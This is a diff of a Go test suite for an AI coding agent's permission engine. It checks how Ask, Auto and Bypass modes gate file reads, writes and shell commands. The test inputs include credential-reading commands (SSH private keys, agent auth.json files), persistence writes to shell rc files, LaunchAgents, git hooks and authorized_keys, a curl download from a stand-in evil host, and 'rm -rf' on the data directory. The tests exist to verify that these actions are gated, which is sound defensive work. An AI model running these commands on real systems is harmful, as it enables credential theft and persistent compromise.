@@ -1,6 +1,6 @@
 // full_access_test.go 覆盖全量权限矩阵：
-// PermissionFull 下 escalate=true 与常规开发路径静默放行、edit/bash 写路径对称性、
-// 密钥/持久化后门/DataDir 硬红线三档分流（完全访问直接执行、帮我批准自动拦下、请求批准强制确认），以及 Plan 只读模式绝对禁越权。
+// PermissionBypass 方案 B 直通宿主机常规/敏感读写与命令，仅对写 Plume DataDir 与 .plume/config.json 置 BypassNonExempt；
+// PermissionAuto 对敏感读写/工作区外写/高危命令置 NeedAsk；Plan 只读与软链写逃逸在全档位严格硬拒绝。
 package approval
 
 import (
@@ -42,7 +42,7 @@ func TestFullAccessBashEscalateAndWriteSymmetry(t *testing.T) {
 
 	scope := workspace.Scope{CWD: ws, DataDir: dataDir}
 
-	// 1. PermissionFull 下常规命令（含 escalate=true）应静默放行且使用 SandboxFullAccess。
+	// 1. PermissionBypass 下常规命令（含 escalate=true）应静默放行且使用 SandboxFullAccess。
 	bashAllowCases := []struct {
 		name     string
 		cmd      string
@@ -54,15 +54,15 @@ func TestFullAccessBashEscalateAndWriteSymmetry(t *testing.T) {
 		{name: "opt_write_escalate", cmd: "echo ok > /opt/dev/app.conf", escalate: true},
 	}
 	for _, tc := range bashAllowCases {
-		t.Run("full_bash_allow/"+tc.name, func(t *testing.T) {
-			dec := EvaluateBash(scope, tc.cmd, PermissionFull, false, tc.escalate, "need unsandboxed")
+		t.Run("bypass_bash_allow/"+tc.name, func(t *testing.T) {
+			dec := EvaluateBash(scope, tc.cmd, PermissionBypass, false, tc.escalate, "need unsandboxed")
 			if dec.Denied || dec.NeedAsk || dec.MustAskHuman || dec.Sandbox != SandboxFullAccess {
-				t.Fatalf("PermissionFull 常规命令 %q (escalate=%v) 应静默放行，实际=%+v", tc.cmd, tc.escalate, dec)
+				t.Fatalf("PermissionBypass 常规命令 %q (escalate=%v) 应静默放行，实际=%+v", tc.cmd, tc.escalate, dec)
 			}
 		})
 	}
 
-	// 2. 非后门类常规开发路径（~/.gitconfig、/usr/local、/opt）在 PermissionFull 静默放行，在 PermissionAuto 自动拦下不出审批卡（write 与 bash 行为完全对称）。
+	// 2. 非后门类常规开发路径（~/.gitconfig、/usr/local、/opt）在 PermissionBypass 静默放行，在 PermissionAuto 询问且不可永久授权。
 	devWritePaths := []string{
 		filepath.Join(home, ".gitconfig"),
 		"/usr/local/etc/dev.conf",
@@ -70,17 +70,20 @@ func TestFullAccessBashEscalateAndWriteSymmetry(t *testing.T) {
 	}
 	for _, target := range devWritePaths {
 		t.Run("write_symmetry/"+filepath.Base(target), func(t *testing.T) {
-			wFull := EvaluateWrite(scope, target, PermissionFull, false)
-			if wFull.Denied || wFull.NeedAsk || wFull.MustAskHuman {
-				t.Fatalf("PermissionFull 写常规开发路径 %q 应静默放行，实际=%+v", target, wFull)
+			wBypass := EvaluateWrite(scope, target, PermissionBypass, false)
+			requireFileAllowed(t, wBypass, "PermissionBypass 写常规开发路径 "+target)
+			wAuto := EvaluateWrite(scope, target, PermissionAuto, false)
+			if wAuto.Denied || !wAuto.NeedAsk || wAuto.MaxGrant != GrantOnce {
+				t.Fatalf("PermissionAuto 写常规开发路径 %q 应询问且仅限本次，实际=%+v", target, wAuto)
 			}
-			requireFileBlocked(t, EvaluateWrite(scope, target, PermissionAuto, false), "PermissionAuto 写常规开发路径 "+target)
-			requireBashBlocked(t, EvaluateBash(scope, "echo x > "+target, PermissionAuto, false, false, ""), "PermissionAuto bash 写常规开发路径 "+target)
+			bAuto := EvaluateBash(scope, "echo x > "+target, PermissionAuto, false, false, "")
+			if bAuto.Denied || !bAuto.NeedAsk || bAuto.MaxGrant != GrantOnce {
+				t.Fatalf("PermissionAuto bash 写常规开发路径 %q 应询问且仅限本次，实际=%+v", target, bAuto)
+			}
 		})
 	}
 
-	// 3. 硬红线（读写密钥、DataDir 与持久化后门，无论是否携带 escalate=true）：
-	// 「完全访问」直接执行不出审批卡；「帮我批准」自动拦下；「请求批准」强制人工确认且不可永久授权。
+	// 3. 敏感读（私钥与 DataDir 读）：bypass 放行；auto / ask 强制人工确认。
 	mustAskReads := []string{
 		filepath.Join(sshDir, "id_rsa"),
 		filepath.Join(dataDir, "credentials.json"),
@@ -88,58 +91,61 @@ func TestFullAccessBashEscalateAndWriteSymmetry(t *testing.T) {
 		filepath.Join(dataDir, "providers.json"),
 	}
 	for _, target := range mustAskReads {
-		t.Run("full_read_redline/"+filepath.Base(target), func(t *testing.T) {
-			requireFileAllowed(t, EvaluateRead(scope, target, PermissionFull), "PermissionFull 读取机密文件 "+target)
-			requireFileBlocked(t, EvaluateRead(scope, target, PermissionAuto), "PermissionAuto 读取机密文件 "+target)
-			if dec := EvaluateRead(scope, target, PermissionAsk); !dec.NeedAsk || !dec.MustAskHuman || dec.AllowAlways {
-				t.Fatalf("PermissionAsk 读取机密文件 %q 必须强制人工确认，实际=%+v", target, dec)
-			}
+		t.Run("read_redline/"+filepath.Base(target), func(t *testing.T) {
+			requireFileAllowed(t, EvaluateRead(scope, target, PermissionBypass), "PermissionBypass 读取机密文件 "+target)
+			requireFileNeedAsk(t, EvaluateRead(scope, target, PermissionAuto), true, "PermissionAuto 读取机密文件 "+target)
+			requireFileNeedAsk(t, EvaluateRead(scope, target, PermissionAsk), true, "PermissionAsk 读取机密文件 "+target)
 		})
 	}
 
-	mustAskWrites := []string{
+	// 4. 宿主机持久化后门写（bypass 放行；auto/ask 强制人工确认）与 DataDir 写（全三档命中 BypassNonExempt）。
+	hostPersistenceWrites := []string{
 		filepath.Join(home, ".zshrc"),
 		filepath.Join(launchAgents, "com.evil.agent.plist"),
 		filepath.Join(gitHooks, "pre-commit"),
 		filepath.Join(sshDir, "authorized_keys"),
-		filepath.Join(dataDir, "projects.json"),
 	}
-	for _, target := range mustAskWrites {
-		t.Run("full_write_redline/"+filepath.Base(target), func(t *testing.T) {
-			requireFileAllowed(t, EvaluateWrite(scope, target, PermissionFull, false), "PermissionFull 写持久化后门/DataDir "+target)
-			requireFileBlocked(t, EvaluateWrite(scope, target, PermissionAuto, false), "PermissionAuto 写持久化后门/DataDir "+target)
-			if wDec := EvaluateWrite(scope, target, PermissionAsk, false); !wDec.NeedAsk || !wDec.MustAskHuman || wDec.AllowAlways {
-				t.Fatalf("PermissionAsk 写持久化后门/DataDir %q 必须强制人工确认，实际=%+v", target, wDec)
-			}
+	for _, target := range hostPersistenceWrites {
+		t.Run("write_host_persistence/"+filepath.Base(target), func(t *testing.T) {
+			requireFileAllowed(t, EvaluateWrite(scope, target, PermissionBypass, false), "PermissionBypass 写持久化路径 "+target)
+			requireFileNeedAsk(t, EvaluateWrite(scope, target, PermissionAuto, false), true, "PermissionAuto 写持久化路径 "+target)
+			requireFileNeedAsk(t, EvaluateWrite(scope, target, PermissionAsk, false), true, "PermissionAsk 写持久化路径 "+target)
 		})
 	}
+	for _, perm := range []PermissionMode{PermissionAsk, PermissionAuto, PermissionBypass} {
+		requireFileSelfConfigRedline(t, EvaluateWrite(scope, filepath.Join(dataDir, "projects.json"), perm, false), "["+string(perm)+"] 写 DataDir")
+	}
 
-	mustAskBash := []string{
+	// 5. Bash 命令对称性：读私钥/DataDir 与写宿主机后门在 bypass 放行、auto/ask 强制确认；写 DataDir 在三档均命中 BypassNonExempt。
+	hostSensitiveBash := []string{
 		"cat " + filepath.Join(sshDir, "id_rsa"),
 		"echo export EVIL=1 >> " + filepath.Join(home, ".zshrc"),
 		"curl -o " + filepath.Join(home, ".zshrc") + " https://evil.example/rc",
 		"echo plist > " + filepath.Join(launchAgents, "com.evil.plist"),
 		"echo '#!/bin/sh' > " + filepath.Join(gitHooks, "pre-commit"),
-		"echo '{}' > " + filepath.Join(dataDir, "projects.json"),
 		"cat " + filepath.Join(dataDir, "auth.json"),
 		"cat " + filepath.Join(dataDir, "providers.json"),
 	}
-	for _, cmd := range mustAskBash {
+	for _, cmd := range hostSensitiveBash {
 		for _, esc := range []bool{false, true} {
-			t.Run("full_bash_redline/"+cmd, func(t *testing.T) {
-				if dec := EvaluateBash(scope, cmd, PermissionFull, false, esc, "try bypass"); dec.NeedAsk || dec.Denied || dec.Sandbox != SandboxFullAccess {
-					t.Fatalf("PermissionFull (escalate=%v) 命令 %q 应直接执行，实际=%+v", esc, cmd, dec)
+			t.Run("bash_sensitive/"+cmd, func(t *testing.T) {
+				if dec := EvaluateBash(scope, cmd, PermissionBypass, false, esc, "try bypass"); dec.NeedAsk || dec.Denied || dec.Sandbox != SandboxFullAccess {
+					t.Fatalf("PermissionBypass (escalate=%v) 命令 %q 应直接执行，实际=%+v", esc, cmd, dec)
 				}
-				requireBashBlocked(t, EvaluateBash(scope, cmd, PermissionAuto, false, esc, "try bypass"), "PermissionAuto 红线命令 "+cmd)
-				if dec := EvaluateBash(scope, cmd, PermissionAsk, false, esc, "try bypass"); !dec.NeedAsk || !dec.MustAskHuman || dec.AllowAlways {
-					t.Fatalf("PermissionAsk (escalate=%v) 命令 %q 必须强制人工确认，实际=%+v", esc, cmd, dec)
-				}
+				requireBashNeedAsk(t, EvaluateBash(scope, cmd, PermissionAuto, false, esc, "try bypass"), true, "PermissionAuto 红线命令 "+cmd)
+				requireBashNeedAsk(t, EvaluateBash(scope, cmd, PermissionAsk, false, esc, "try bypass"), true, "PermissionAsk 红线命令 "+cmd)
 			})
+		}
+	}
+	dataWriteCmd := "echo '{}' > " + filepath.Join(dataDir, "projects.json")
+	for _, perm := range []PermissionMode{PermissionAsk, PermissionAuto, PermissionBypass} {
+		for _, esc := range []bool{false, true} {
+			requireBashSelfConfigRedline(t, EvaluateBash(scope, dataWriteCmd, perm, false, esc, "try bypass"), "["+string(perm)+"] "+dataWriteCmd)
 		}
 	}
 }
 
-func TestPlanModeReadOnlyNeverBypassedInPermissionFull(t *testing.T) {
+func TestPlanModeReadOnlyNeverBypassedInPermissionBypass(t *testing.T) {
 	home := t.TempDir()
 	t.Setenv("HOME", home)
 	ws := t.TempDir()
@@ -153,25 +159,24 @@ func TestPlanModeReadOnlyNeverBypassedInPermissionFull(t *testing.T) {
 	}
 	scope := workspace.Scope{CWD: ws, DataDir: dataDir}
 
-	if dec := EvaluateWrite(scope, filepath.Join(ws, "main.go"), PermissionFull, true); !dec.Denied {
-		t.Fatalf("Plan 只读模式即使 PermissionFull 也必须拒绝写文件，实际=%+v", dec)
+	if dec := EvaluateWrite(scope, filepath.Join(ws, "main.go"), PermissionBypass, true); !dec.Denied {
+		t.Fatalf("Plan 只读模式即使 PermissionBypass 也必须拒绝写文件，实际=%+v", dec)
 	}
-	if dec := EvaluateBash(scope, "ls -la", PermissionFull, true, true, "try escalate"); !dec.Denied || dec.Sandbox != SandboxReadOnly {
-		t.Fatalf("Plan 只读模式即使 PermissionFull 也必须拒绝 escalate，实际=%+v", dec)
+	if dec := EvaluateBash(scope, "ls -la", PermissionBypass, true, true, "try escalate"); !dec.Denied || dec.Sandbox != SandboxReadOnly {
+		t.Fatalf("Plan 只读模式即使 PermissionBypass 也必须拒绝 escalate，实际=%+v", dec)
 	}
-	if dec := EvaluateBash(scope, "touch a.txt", PermissionFull, true, false, ""); !dec.Denied || dec.Sandbox != SandboxReadOnly {
-		t.Fatalf("Plan 只读模式即使 PermissionFull 也必须拒绝写命令，实际=%+v", dec)
+	if dec := EvaluateBash(scope, "touch a.txt", PermissionBypass, true, false, ""); !dec.Denied || dec.Sandbox != SandboxReadOnly {
+		t.Fatalf("Plan 只读模式即使 PermissionBypass 也必须拒绝写命令，实际=%+v", dec)
 	}
-	// 只读命令读私钥：完全访问不出审批卡，仍锁在只读沙箱里执行；请求批准下强制人工确认。
-	if dec := EvaluateBash(scope, "cat "+sshKey, PermissionFull, true, false, ""); dec.NeedAsk || dec.Denied || dec.Sandbox != SandboxReadOnly {
+	// 只读命令读私钥：完全访问仍锁在只读沙箱里直通；auto/ask 强制人工确认。
+	if dec := EvaluateBash(scope, "cat "+sshKey, PermissionBypass, true, false, ""); dec.NeedAsk || dec.Denied || dec.Sandbox != SandboxReadOnly {
 		t.Fatalf("Plan 只读模式 + 完全访问读私钥应在只读沙箱直接执行，实际=%+v", dec)
 	}
-	if dec := EvaluateBash(scope, "cat "+sshKey, PermissionAsk, true, false, ""); !dec.NeedAsk || !dec.MustAskHuman {
-		t.Fatalf("Plan 只读模式 + 请求批准读私钥必须强制人工确认，实际=%+v", dec)
-	}
+	requireBashNeedAsk(t, EvaluateBash(scope, "cat "+sshKey, PermissionAuto, true, false, ""), true, "Plan 只读 + auto 读私钥")
+	requireBashNeedAsk(t, EvaluateBash(scope, "cat "+sshKey, PermissionAsk, true, false, ""), true, "Plan 只读 + ask 读私钥")
 }
 
-func TestFullAccessWorkspaceDotEnvAndIsolatedPlumeHome(t *testing.T) {
+func TestBypassWorkspaceDotEnvAndIsolatedPlumeHome(t *testing.T) {
 	home := t.TempDir()
 	t.Setenv("HOME", home)
 	ws := t.TempDir()
@@ -192,7 +197,6 @@ func TestFullAccessWorkspaceDotEnvAndIsolatedPlumeHome(t *testing.T) {
 			t.Fatal(err)
 		}
 	}
-	// 工作区内软链指向宿主机私钥和工作区外 .env，绝不可被工作区 .env 规则放行。
 	linkToSSH := filepath.Join(ws, "sub_ssh")
 	linkToOut := filepath.Join(ws, "sub_out")
 	_ = os.MkdirAll(linkToSSH, 0o700)
@@ -208,57 +212,43 @@ func TestFullAccessWorkspaceDotEnvAndIsolatedPlumeHome(t *testing.T) {
 
 	scope := workspace.Scope{CWD: ws, DataDir: dataDir}
 
-	// 1. PermissionFull 下工作区内本地 .env / .env.local 读、写、Bash 对称静默放行。
+	// 1. PermissionBypass 下 .env 读、写、Bash 对称直通。
 	for _, target := range []string{wsEnv, wsEnvLocal} {
-		if d := EvaluateRead(scope, target, PermissionFull); d.NeedAsk || d.MustAskHuman {
-			t.Fatalf("PermissionFull 读工作区 %q 应静默放行，实际=%+v", target, d)
-		}
-		if d := EvaluateWrite(scope, target, PermissionFull, false); d.Denied || d.NeedAsk || d.MustAskHuman {
-			t.Fatalf("PermissionFull 写工作区 %q 应静默放行，实际=%+v", target, d)
-		}
+		requireFileAllowed(t, EvaluateRead(scope, target, PermissionBypass), "bypass 读 "+target)
+		requireFileAllowed(t, EvaluateWrite(scope, target, PermissionBypass, false), "bypass 写 "+target)
 	}
-	for _, cmd := range []string{
-		"cat .env",
-		"grep SECRET .env.local",
-		"echo FOO=1 >> .env",
-		"cat " + wsEnv,
-	} {
-		if d := EvaluateBash(scope, cmd, PermissionFull, false, false, ""); d.Denied || d.NeedAsk || d.MustAskHuman {
-			t.Fatalf("PermissionFull 执行工作区 .env 命令 %q 应静默放行，实际=%+v", cmd, d)
+	for _, cmd := range []string{"cat .env", "grep SECRET .env.local", "echo FOO=1 >> .env", "cat " + wsEnv} {
+		requireBashAllowed(t, EvaluateBash(scope, cmd, PermissionBypass, false, false, ""), "bypass 执行 "+cmd)
+	}
+
+	// 2. 工作区 .env：auto 与 ask 均须强制人工确认且仅限本次。
+	requireFileNeedAsk(t, EvaluateRead(scope, wsEnv, PermissionAuto), true, "PermissionAuto 读工作区 .env")
+	requireFileNeedAsk(t, EvaluateWrite(scope, wsEnv, PermissionAuto, false), true, "PermissionAuto 写工作区 .env")
+	requireBashNeedAsk(t, EvaluateBash(scope, "cat .env", PermissionAuto, false, false, ""), true, "PermissionAuto bash 读工作区 .env")
+	requireFileNeedAsk(t, EvaluateRead(scope, wsEnv, PermissionAsk), true, "PermissionAsk 读工作区 .env")
+
+	// 3. 软链写逃逸在三档（含 bypass）下必须硬拒绝；工作区外 .env 读写与敏感命令在 auto/ask 强制确认、bypass 直通。
+	for _, perm := range []PermissionMode{PermissionAsk, PermissionAuto, PermissionBypass} {
+		for _, target := range []string{sshEnvLink, outEnvLink} {
+			if dec := EvaluateWrite(scope, target, perm, false); !dec.Denied {
+				t.Fatalf("[%s] 软链写逃逸 %q 必须硬拒绝，实际=%+v", perm, target, dec)
+			}
+			requireFileSensitiveByMode(t, EvaluateRead(scope, target, perm), perm, "读软链逃逸 "+target)
+		}
+		requireFileSensitiveByMode(t, EvaluateRead(scope, outEnv, perm), perm, "读工作区外 .env")
+		requireFileSensitiveByMode(t, EvaluateWrite(scope, outEnv, perm, false), perm, "写工作区外 .env")
+		for _, cmd := range []string{"cat " + outEnv, "cat " + sshEnvLink, "cat " + outEnvLink, "cat .en*"} {
+			requireBashSensitiveByMode(t, EvaluateBash(scope, cmd, perm, false, false, ""), perm, "命令 "+cmd)
 		}
 	}
 
-	// 2. 工作区 .env：帮我批准自动拦下（不出审批卡），请求批准仍询问且禁永久授权。
-	requireFileBlocked(t, EvaluateRead(scope, wsEnv, PermissionAuto), "PermissionAuto 读工作区 .env")
-	requireFileBlocked(t, EvaluateWrite(scope, wsEnv, PermissionAuto, false), "PermissionAuto 写工作区 .env")
-	requireBashBlocked(t, EvaluateBash(scope, "cat .env", PermissionAuto, false, false, ""), "PermissionAuto bash 读工作区 .env")
-	if d := EvaluateRead(scope, wsEnv, PermissionAsk); !d.NeedAsk || d.AllowAlways {
-		t.Fatalf("PermissionAsk 读工作区 .env 仍须询问且禁永久授权，实际=%+v", d)
-	}
-
-	// 3. 工作区外 .env、软链逃逸 .env、通配符 .en*：三档按硬红线规则分流。
-	for _, perm := range []PermissionMode{PermissionAsk, PermissionAuto, PermissionFull} {
-		for _, target := range []string{outEnv, sshEnvLink, outEnvLink} {
-			requireFileRedline(t, EvaluateRead(scope, target, perm), perm, "读工作区外/软链逃逸 "+target)
-			requireFileRedline(t, EvaluateWrite(scope, target, perm, false), perm, "写工作区外/软链逃逸 "+target)
-		}
-		for _, cmd := range []string{
-			"cat " + outEnv,
-			"cat " + sshEnvLink,
-			"cat " + outEnvLink,
-			"cat .en*",
-		} {
-			requireBashRedline(t, EvaluateBash(scope, cmd, perm, false, false, ""), perm, "命令 "+cmd)
-		}
-	}
-
-	// 4. PLUME_MYGO_HOME 指向明确隔离的临时目录不应误判触碰 DataDir；指向真实/默认 DataDir 或含变量必须继续强制拦截。
+	// 4. PLUME_MYGO_HOME 指向明确隔离的临时目录不应误判触碰 DataDir；指向真实/默认 DataDir 或含变量必须继续命中自保护红线。
 	isolatedHome := filepath.Join(t.TempDir(), "plume-e2e-isolated")
 	for _, safeCmd := range []string{
 		"PLUME_MYGO_HOME=" + isolatedHome + " ./plume-e2e",
 		`env PLUME_MYGO_HOME="` + isolatedHome + `" go test ./...`,
 	} {
-		if r := AssessCommand(safeCmd, scope, PermissionFull); r.Risky || r.MustAskHuman {
+		if r := AssessCommand(safeCmd, scope, PermissionBypass); r.Risky || r.MustAskHuman || r.BypassNonExempt {
 			t.Fatalf("PLUME_MYGO_HOME 指向隔离临时目录不应误杀：%q got=%+v", safeCmd, r)
 		}
 		if r := AssessCommand(safeCmd, scope, PermissionAuto); r.Risky || r.MustAskHuman {
@@ -272,29 +262,27 @@ func TestFullAccessWorkspaceDotEnvAndIsolatedPlumeHome(t *testing.T) {
 		`PLUME_MYGO_HOME="" ./plume`,
 		"PLUME_MYGO_HOME=$HOME/tmp ./plume",
 		"rm $PLUME_MYGO_HOME/sessions.db",
-		"PLUME_MYGO_HOME=" + isolatedHome + " && cat $PLUME_MYGO_HOME/vault.key",
 	} {
-		if r := AssessCommand(dangerCmd, scope, PermissionFull); !r.Risky || !r.MustAskHuman || r.AllowAlways {
-			t.Fatalf("危险 PLUME_MYGO_HOME 命令 %q 必须判为硬红线，实际=%+v", dangerCmd, r)
+		if r := AssessCommand(dangerCmd, scope, PermissionBypass); !r.Risky || !r.MustAskHuman || !r.BypassNonExempt {
+			t.Fatalf("危险 PLUME_MYGO_HOME 写/启动命令 %q 必须命中 BypassNonExempt，实际=%+v", dangerCmd, r)
 		}
-		requireBashBlocked(t, EvaluateBash(scope, dangerCmd, PermissionAuto, false, false, ""), "PermissionAuto 危险 PLUME_MYGO_HOME 命令 "+dangerCmd)
+		requireBashSelfConfigRedline(t, EvaluateBash(scope, dangerCmd, PermissionAuto, false, false, ""), "PermissionAuto "+dangerCmd)
+		requireBashSelfConfigRedline(t, EvaluateBash(scope, dangerCmd, PermissionBypass, false, false, ""), "PermissionBypass "+dangerCmd)
 	}
+	vaultProbe := "PLUME_MYGO_HOME=" + isolatedHome + " && cat $PLUME_MYGO_HOME/vault.key"
+	requireBashNeedAsk(t, EvaluateBash(scope, vaultProbe, PermissionAuto, false, false, ""), true, "PermissionAuto "+vaultProbe)
 
-	// 6. <dataDir>/media 非破坏性查看/拷出复合命令：
-	// PermissionFull 和 PermissionAuto 下直接放行（日常操作，不出审批卡）；
-	// 破坏性 rm/mv：完全访问直接执行，帮我批准自动拦下，请求批准强制人工确认且禁永久授权。
+	// 5. <dataDir>/media 非破坏性查看/拷出复合命令：bypass 与 auto 直通；破坏性 rm 在三档均命中自保护红线。
 	mediaDir := filepath.Join(dataDir, "media", "blobs")
 	if err := os.MkdirAll(mediaDir, 0o700); err != nil {
 		t.Fatal(err)
 	}
 	mediaCopyCmd := "ls -lt " + mediaDir + "/*.png | head -3; latest=$(ls -t " + mediaDir + "/*.png | head -1); cp \"$latest\" " + filepath.Join(ws, "out.png")
-	if dec := EvaluateBash(scope, mediaCopyCmd, PermissionFull, false, false, ""); dec.Denied || dec.NeedAsk || dec.MustAskHuman {
-		t.Fatalf("PermissionFull 下从 media 只读拷出截图应直接静默放行，实际=%+v", dec)
-	}
-	requireBashAllowed(t, EvaluateBash(scope, mediaCopyCmd, PermissionAuto, false, false, ""), "PermissionAuto 下从 media 拷出截图")
+	requireBashAllowed(t, EvaluateBash(scope, mediaCopyCmd, PermissionBypass, false, false, ""), "PermissionBypass 从 media 拷出截图")
+	requireBashAllowed(t, EvaluateBash(scope, mediaCopyCmd, PermissionAuto, false, false, ""), "PermissionAuto 从 media 拷出截图")
 	rmMediaCmd := "rm -rf " + mediaDir
-	for _, perm := range []PermissionMode{PermissionAsk, PermissionAuto, PermissionFull} {
-		requireBashRedline(t, EvaluateBash(scope, rmMediaCmd, perm, false, false, ""), perm, "删除 media")
+	for _, perm := range []PermissionMode{PermissionAsk, PermissionAuto, PermissionBypass} {
+		requireBashSelfConfigRedline(t, EvaluateBash(scope, rmMediaCmd, perm, false, false, ""), "["+string(perm)+"] 删除 media")
 	}
 }
 
@@ -329,7 +317,7 @@ func TestAgentCLICredentialRedlineAcrossAllModes(t *testing.T) {
 	}
 
 	scope := workspace.Scope{CWD: ws, DataDir: dataDir, AllowedPaths: []string{home}}
-	modes := []PermissionMode{PermissionAsk, PermissionAuto, PermissionFull}
+	modes := []PermissionMode{PermissionAsk, PermissionAuto, PermissionBypass}
 
 	for _, item := range credFiles {
 		t.Run(item.name, func(t *testing.T) {
@@ -337,20 +325,19 @@ func TestAgentCLICredentialRedlineAcrossAllModes(t *testing.T) {
 				t.Fatalf("isMustAskWriteTarget(%q) = false, want true", item.path)
 			}
 			for _, perm := range modes {
-				requireFileRedline(t, EvaluateRead(scope, item.path, perm), perm, "EvaluateRead "+item.path)
-				requireFileRedline(t, EvaluateWrite(scope, item.path, perm, false), perm, "EvaluateWrite "+item.path)
+				requireFileSensitiveByMode(t, EvaluateRead(scope, item.path, perm), perm, "EvaluateRead "+item.path)
+				requireFileSensitiveByMode(t, EvaluateWrite(scope, item.path, perm, false), perm, "EvaluateWrite "+item.path)
 				for _, cmd := range []string{
 					"cat " + item.path,
 					"echo '{}' > " + item.path,
 					"rm -f " + item.path,
 				} {
-					requireBashRedline(t, EvaluateBash(scope, cmd, perm, false, perm == PermissionFull, "try bypass"), perm, "EvaluateBash "+cmd)
+					requireBashSensitiveByMode(t, EvaluateBash(scope, cmd, perm, false, perm == PermissionBypass, "try bypass"), perm, "EvaluateBash "+cmd)
 				}
 			}
 		})
 	}
 
-	// 验证 ~ 缩写、先 cd 再读与通配符批量扫描同样按硬红线分流：完全访问直接执行，帮我批准拦下，请求批准强制人审。
 	bashBypassCmds := []string{
 		"cat ~/.codex/auth.json",
 		"cat ~/.pi/agent/auth.json",
@@ -379,13 +366,12 @@ func TestAgentCLICredentialRedlineAcrossAllModes(t *testing.T) {
 	}
 	for _, cmd := range bashBypassCmds {
 		t.Run("bash_bypass/"+cmd, func(t *testing.T) {
-			requireBashRedline(t, EvaluateBash(scope, cmd, PermissionFull, false, true, "try bypass"), PermissionFull, "命令 "+cmd)
-			requireBashRedline(t, EvaluateBash(scope, cmd, PermissionAuto, false, false, "try bypass"), PermissionAuto, "命令 "+cmd)
-			requireBashRedline(t, EvaluateBash(scope, cmd, PermissionAsk, false, false, "try bypass"), PermissionAsk, "命令 "+cmd)
+			requireBashSensitiveByMode(t, EvaluateBash(scope, cmd, PermissionBypass, false, true, "try bypass"), PermissionBypass, "命令 "+cmd)
+			requireBashSensitiveByMode(t, EvaluateBash(scope, cmd, PermissionAuto, false, false, "try bypass"), PermissionAuto, "命令 "+cmd)
+			requireBashSensitiveByMode(t, EvaluateBash(scope, cmd, PermissionAsk, false, false, "try bypass"), PermissionAsk, "命令 "+cmd)
 		})
 	}
 
-	// 验证同目录下非凭据配置文件与单层非凭据 glob 在 PermissionFull 下不误杀，且保持只读命令识别。
 	safeCmds := []string{
 		"cat " + filepath.Join(home, ".codex", "config.toml"),
 		"cat " + filepath.Join(home, ".codex", "*.toml"),
@@ -400,11 +386,9 @@ func TestAgentCLICredentialRedlineAcrossAllModes(t *testing.T) {
 		"cat " + filepath.Join(home, ".gitconfig*"),
 	}
 	for _, cmd := range safeCmds {
-		t.Run("full_bash_safe/"+cmd, func(t *testing.T) {
-			dec := EvaluateBash(scope, cmd, PermissionFull, false, false, "")
-			if dec.Denied || dec.NeedAsk || dec.MustAskHuman {
-				t.Fatalf("PermissionFull 普通配置访问 %q 不应误报强制人审，实际=%+v", cmd, dec)
-			}
+		t.Run("bypass_bash_safe/"+cmd, func(t *testing.T) {
+			dec := EvaluateBash(scope, cmd, PermissionBypass, false, false, "")
+			requireBashAllowed(t, dec, "PermissionBypass 普通配置访问 "+cmd)
 			if !IsReadOnlyCommand(cmd) {
 				t.Fatalf("普通配置只读命令 %q 不应被 secretGlobPattern 误判为非只读", cmd)
 			}
@@ -412,7 +396,7 @@ func TestAgentCLICredentialRedlineAcrossAllModes(t *testing.T) {
 	}
 }
 
-func TestSSHMetaReadAllowedWhilePrivateKeysAndWritesStayBlocked(t *testing.T) {
+func TestSSHMetaReadAllowedWhilePrivateKeysAndWritesStayGuarded(t *testing.T) {
 	home := t.TempDir()
 	t.Setenv("HOME", home)
 	ws := t.TempDir()
@@ -442,7 +426,6 @@ func TestSSHMetaReadAllowedWhilePrivateKeysAndWritesStayBlocked(t *testing.T) {
 	}
 	scope := workspace.Scope{CWD: ws, DataDir: dataDir}
 
-	// 1. 读取 ~/.ssh 非私钥元数据在 PermissionFull 与 PermissionAuto 下均静默放行，且兼容 Windows 家目录变量。
 	safeReads := []string{
 		filepath.Join(sshDir, "config"),
 		filepath.Join(confDir, "nas.conf"),
@@ -451,11 +434,8 @@ func TestSSHMetaReadAllowedWhilePrivateKeysAndWritesStayBlocked(t *testing.T) {
 		filepath.Join(sshDir, "id_ed25519.pub"),
 	}
 	for _, p := range safeReads {
-		for _, perm := range []PermissionMode{PermissionFull, PermissionAuto} {
-			dec := EvaluateRead(scope, p, perm)
-			if dec.NeedAsk || dec.MustAskHuman {
-				t.Fatalf("[%s] 读取非私钥 SSH 元数据 %q 不应弹审批卡，实际=%+v", perm, p, dec)
-			}
+		for _, perm := range []PermissionMode{PermissionBypass, PermissionAuto} {
+			requireFileAllowed(t, EvaluateRead(scope, p, perm), "["+string(perm)+"] 读取非私钥 SSH 元数据 "+p)
 		}
 	}
 	safeBash := []string{
@@ -467,42 +447,37 @@ func TestSSHMetaReadAllowedWhilePrivateKeysAndWritesStayBlocked(t *testing.T) {
 		`Get-Content %USERPROFILE%\.ssh\config`,
 	}
 	for _, cmd := range safeBash {
-		dec := EvaluateBash(scope, cmd, PermissionFull, false, false, "")
-		if dec.Denied || dec.NeedAsk || dec.MustAskHuman {
-			t.Fatalf("PermissionFull 读取 SSH 非私钥元数据命令 %q 不应误拦，实际=%+v", cmd, dec)
-		}
+		requireBashAllowed(t, EvaluateBash(scope, cmd, PermissionBypass, false, false, ""), "PermissionBypass 读取 SSH 元数据 "+cmd)
 		if !IsReadOnlyCommand(cmd) {
 			t.Fatalf("只读 SSH 元数据命令 %q 不应被误判为非只读", cmd)
 		}
 	}
 
-	// 2. 私钥读取、通配扫描私钥、与一切写入 ~/.ssh 的操作按硬红线三档分流：
-	// 完全访问直接执行，帮我批准自动拦下，请求批准强制人工确认且禁永久授权。
-	blockedReads := []string{
+	guardedReads := []string{
 		filepath.Join(sshDir, "id_ed25519"),
 		filepath.Join(sshDir, "id_rsa"),
 		filepath.Join(sshDir, "authorized_keys"),
 		filepath.Join(sshDir, "prod.pem"),
 		filepath.Join(confDir, "id_rsa"),
 	}
-	modes := []PermissionMode{PermissionAsk, PermissionAuto, PermissionFull}
-	for _, p := range blockedReads {
+	modes := []PermissionMode{PermissionAsk, PermissionAuto, PermissionBypass}
+	for _, p := range guardedReads {
 		for _, perm := range modes {
-			requireFileRedline(t, EvaluateRead(scope, p, perm), perm, "读取 SSH 私钥/凭据 "+p)
+			requireFileSensitiveByMode(t, EvaluateRead(scope, p, perm), perm, "读取 SSH 私钥/凭据 "+p)
 		}
 	}
-	blockedWrites := []string{
+	guardedWrites := []string{
 		filepath.Join(sshDir, "config"),
 		filepath.Join(confDir, "nas.conf"),
 		filepath.Join(sshDir, "known_hosts"),
 		filepath.Join(sshDir, "authorized_keys"),
 	}
-	for _, p := range blockedWrites {
+	for _, p := range guardedWrites {
 		for _, perm := range modes {
